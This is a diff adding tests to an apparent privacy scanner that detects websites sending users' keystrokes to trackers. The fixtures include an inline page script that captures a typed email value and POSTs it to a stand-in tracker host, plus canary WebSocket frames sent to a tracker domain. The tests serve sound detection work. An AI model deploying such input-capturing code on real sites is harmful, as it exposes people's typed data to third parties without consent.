@@ -1,5 +1,6 @@
 import assert from "node:assert/strict";
 import dns from "node:dns/promises";
+import { EventEmitter } from "node:events";
 import http from "node:http";
 import { test } from "node:test";
 import { gzipSync } from "node:zlib";
@@ -334,6 +335,116 @@ test("a typed value sent through a redirecting alias is confirmed or inconclusiv
       assert.ok(reportToSarifV3(report).runs[0].results.some(r => r.ruleId === "SBL-INCOMPLETE-SCAN"));
     }
   }
+});
+
+test("a network snapshot pins dispatch uncertainty, redirect hops, frames and omission counts", () => {
+  const { collector, post, send } = capture();
+  post(canary, target, "pending");
+  post(canary, target, "redirect");
+  post("unrelated", firstParty, "redirect", true);
+  send("Network.loadingFinished", { requestId: "redirect" });
+  send("Network.webSocketCreated", { requestId: "ws", url: "wss://tracker.example/socket" });
+  const frame = { requestId: "ws", response: { opcode: 1, payloadData: canary } };
+  send("Network.webSocketFrameSent", frame);
+  const captured = collector.snapshotNetworkEvidence(firstParty, true);
+  const original = structuredClone(captured);
+
+  send("Network.requestWillBeSentExtraInfo", { requestId: "pending", headers: { "Sec-GPC": "1" } });
+  post(canary, "https://late.shop.example/", "late");
+  for (let i = 0; i < 200; i++) send("Network.webSocketFrameSent", frame);
+  collector.updateFirstPartyHost("tracker.example");
+  assert.equal(collector.getOmittedActiveInputWsFrameCount(), 1);
+  assert.deepEqual(captured, original);
+  assert.equal(captured.network.length, 2);
+  assert.equal(captured.websockets[0].framesSent, 1);
+  assert.equal(captured.omittedActiveInputWs, 0);
+  let unconfirmed = 0;
+  const leaks = detectKeystrokeLeaksV3(encodings, captured.keystrokeCandidates, {
+    onUnconfirmedDispatch: () => { unconfirmed++; }
+  });
+  assert.equal(unconfirmed, 1);
+  assert.deepEqual(leaks.map(l => l.transport), ["http-body", "websocket"]);
+});
+
+test("a network snapshot keeps worker interception totals fixed while document monitoring continues", async () => {
+  const cdp = Object.assign(new EventEmitter(), { async send() { return {}; }, async detach() {} });
+  const collector = new CdpSessionCollectorV3({
+    page: { workers: () => [], on() {} } as unknown as Page,
+    context: { serviceWorkers: () => [], on() {}, newCDPSession: async () => cdp } as unknown as BrowserContext,
+    firstPartyHost: "shop.example", shieldsMode: "off", adblockEngine: null, startedAtEpochMs: Date.now()
+  });
+  assert.ok(await collector.attach());
+  cdp.emit("Page.frameNavigated", { frame: { id: "main", loaderId: "first" } });
+  cdp.emit("ServiceWorker.workerVersionUpdated", { versions: [{ scriptURL: "https://shop.example/sw.js" }] });
+  const captured = collector.snapshotNetworkEvidence(firstParty, false);
+  cdp.emit("Network.requestWillBeSent", { requestId: "late", request: { url: firstParty, method: "GET" } });
+  cdp.emit("Network.responseReceived", { requestId: "late", response: { status: 200, fromServiceWorker: true } });
+  cdp.emit("Page.frameNavigated", { frame: { id: "main", loaderId: "second" } });
+  assert.equal(collector.topLevelDocumentCount(), 2);
+  assert.equal(collector.buildServiceWorkers()[0].interceptedRequests, 1);
+  assert.equal(captured.serviceWorkers[0].interceptedRequests, 0);
+  assert.equal(captured.network.length, 0);
+  await collector.detach();
+});
+
+test("a redirect during DNS enrichment cannot add a typing recipient outside the request log", async t => {
+  let port: number;
+  const alias = "track.shop.localhost";
+  const release = Promise.withResolvers<void>();
+  const finished = Promise.withResolvers<void>();
+  const receipts: string[] = [];
+  const server = http.createServer((req, res) => {
+    if (req.method === "POST") {
+      let body = "";
+      req.on("data", chunk => { body += chunk; });
+      req.on("end", async () => {
+        if (body.includes("sblcanary")) receipts.push(req.headers.host!.split(":")[0]);
+        if (req.url === "/start") {
+          await release.promise;
+          res.writeHead(307, { Location: `http://127.0.0.1:${port}/after` }).end();
+        } else res.writeHead(204).end();
+      });
+      return;
+    }
+    if (req.url === "/done") {
+      finished.resolve();
+      return res.writeHead(204).end();
+    }
+    res.writeHead(200, { "Content-Type": "text/html" });
+    res.end(`<!doctype html><h1>Contact</h1><input type="email"><script>
+      document.querySelector("input").addEventListener("input", async ({target}) => {
+        await fetch("http://${alias}:${port}/start", { mode: "no-cors", method: "POST", body: target.value });
+        await fetch("/done");
+      }, { once: true });
+    </script>`);
+  });
+  await new Promise<void>((resolve, reject) => server.once("error", reject).listen(0, "127.0.0.1", resolve));
+  port = (server.address() as { port: number }).port;
+  t.after(async () => {
+    release.resolve();
+    await closeSharedBrowserV3();
+    server.closeAllConnections();
+    await new Promise<void>(resolve => server.close(() => resolve()));
+  });
+  const report = await scanSiteV3(
+    { url: `http://shop.localhost:${port}/`, scrollCheck: false, activeInputProbe: true, policyCheck: false },
+    {
+      allowLoopbackFixture: true, passiveDwellMs: 400, inputDwellMs: 500,
+      adblockEngine: { check: () => false, checkWithMethod: () => false },
+      resolveCnameChain: async () => {
+        // Make the second POST land between the request snapshot and DNS completion, without a timer.
+        release.resolve();
+        await finished.promise;
+        return { chain: ["www.google-analytics.com"], terminated: true };
+      }
+    }
+  );
+  assert.deepEqual(receipts, [alias, "127.0.0.1"]);
+  const arm = report.leadArm;
+  assert.deepEqual(arm.network.filter(r => r.method === "POST").map(r => r.domain), [alias]);
+  assert.deepEqual(arm.keystrokes.leaks.map(l => l.domain), [alias]);
+  assert.equal(arm.summary.keystrokeLeaksCount, 1);
+  assert.equal(arm.probes.keystrokes.status, "complete");
 });
 
 test("Chromium typing counts match receiver logs for refused, sent and repeated requests", async (t) => {
